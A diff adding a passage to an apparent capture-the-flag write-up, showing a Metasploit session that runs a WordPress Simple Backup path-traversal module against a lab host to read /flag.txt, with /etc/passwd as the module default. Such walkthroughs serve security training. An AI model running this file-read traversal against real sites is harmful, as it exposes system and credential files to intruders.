@@ -134,3 +134,56 @@ Nmap done: 1 IP address (1 host up) scanned in 36.98 seconds
 
 <img width="2402" height="926" alt="image" src="https://github.com/user-attachments/assets/66e0abf7-2fb7-43a9-9489-24e4220a8328" />
 
+
+```
+msf > search wordpress 2.7.10
+
+Matching Modules
+================
+
+   #  Name                                               Disclosure Date  Rank    Check  Description
+   -  ----                                               ---------------  ----    -----  -----------
+   0  auxiliary/scanner/http/wp_simple_backup_file_read  .                normal  No     WordPress Simple Backup File Read Vulnerability
+
+
+Interact with a module by name or index. For example info 0, use 0 or use auxiliary/scanner/http/wp_simple_backup_file_read
+
+msf > use auxiliary/scanner/http/wp_simple_backup_file_read
+msf auxiliary(scanner/http/wp_simple_backup_file_read) > show options
+
+Module options (auxiliary/scanner/http/wp_simple_backup_file_read):
+
+   Name       Current Setting  Required  Description
+   ----       ---------------  --------  -----------
+   DEPTH      6                yes       Traversal Depth (to reach the root folder)
+   FILEPATH   /etc/passwd      yes       The path to the file to read
+   Proxies                     no        A proxy chain of format type:host:port[,type:host:port][...]. Supported proxies: socks4
+                                         , socks5, socks5h, http, sapni
+   RHOSTS                      yes       The target host(s), see https://docs.metasploit.com/docs/using-metasploit/basics/using-
+                                         metasploit.html
+   RPORT      80               yes       The target port (TCP)
+   SSL        false            no        Negotiate SSL/TLS for outgoing connections
+   TARGETURI  /                yes       The base path to the wordpress application
+   THREADS    1                yes       The number of concurrent threads (max one per host)
+   VHOST                       no        HTTP server virtual host
+
+
+View the full module info with the info, or info -d command.
+
+msf auxiliary(scanner/http/wp_simple_backup_file_read) > set RHOST 154.57.164.81
+RHOST => 154.57.164.81
+msf auxiliary(scanner/http/wp_simple_backup_file_read) > set RPORT 30143
+RPORT => 30143
+
+msf auxiliary(scanner/http/wp_simple_backup_file_read) > set FILEPATH /flag.txt
+FILEPATH => /flag.txt
+msf auxiliary(scanner/http/wp_simple_backup_file_read) > exploit
+[+] File saved in: /root/.msf4/loot/20260721141112_default_154.57.164.81_simplebackup.tra_114832.txt
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf auxiliary(scanner/http/wp_simple_backup_file_read) > cat /root/.msf4/loot/20260721141112_default_154.57.164.81_simplebackup.tra_114832.txt
+
+```
+<img width="2650" height="1386" alt="image" src="https://github.com/user-attachments/assets/b2f58c30-d84c-4e3c-ab9c-d9a9bbdcdde2" />
+
+
